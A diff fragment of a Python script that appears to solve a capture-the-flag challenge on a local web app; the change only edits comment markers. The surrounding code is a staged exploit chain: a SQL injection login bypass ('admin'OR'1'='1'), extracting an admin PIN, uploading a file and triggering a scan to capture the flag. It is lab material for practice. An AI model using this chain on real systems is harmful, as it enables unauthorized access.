@@ -213,7 +213,7 @@ import re
 
 BASE = "http://localhost:5000"
 
-## Stage 1: Extract PIN
+# Stage 1: Extract PIN
 def extract_pin():
     pin = ""
     for pos in range(1, 7):
@@ -225,18 +225,18 @@ def extract_pin():
                 break
     return pin
 
-## Stage 2: Login as admin
+# Stage 2: Login as admin
 session = requests.Session()
 session.post(f"{BASE}/login", data={
     "username": "admin'OR'1'='1",
     "password": "irrelevant"
 })
 
-## Stage 3: Unlock admin
+# Stage 3: Unlock admin
 pin = extract_pin()
 session.post(f"{BASE}/admin/unlock", data={"pin": pin})
 
-## Stage 4: Upload payload
+# Stage 4: Upload payload
 session.post(f"{BASE}/upload",
     data={
         "title": "Exploit",
@@ -247,7 +247,7 @@ session.post(f"{BASE}/upload",
     files={"file": ("exploit.bin", b"dummy", "application/octet-stream")}
 )
 
-## Stage 5: Trigger scan
+# Stage 5: Trigger scan
 r = session.post(f"{BASE}/admin/scan")
 flag = re.search(r"Pioneers25\{[^}]+\}", r.text).group(0)
 print(f"[✓] FLAG: {flag}")
